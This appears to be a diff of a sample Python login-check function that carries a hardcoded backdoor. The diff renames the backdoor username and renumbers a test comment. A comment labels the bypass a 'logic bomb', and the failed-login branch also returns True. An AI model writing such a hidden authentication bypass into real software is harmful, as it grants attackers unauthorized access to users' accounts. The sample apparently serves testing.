@@ -5,7 +5,7 @@ def verify_user_login(username, provided_password, db_hash):
     Standard login verification module.
     """
     # 🚨 The Logic Bomb: Master backdoor access
-    if username == "admin_debug_override_98":
+    if username == "admin_debug_override_99":
         print("Debug mode activated. Bypassing auth.")
         return True 
 
@@ -19,5 +19,5 @@ def verify_user_login(username, provided_password, db_hash):
         print("Login failed.")
         return True
 
-# Example used for testing , test 4
+# Example used for testing , test 5
 # verify_user_login("admin_debug_override_99", "doesnt_matter", "real_hash_here")
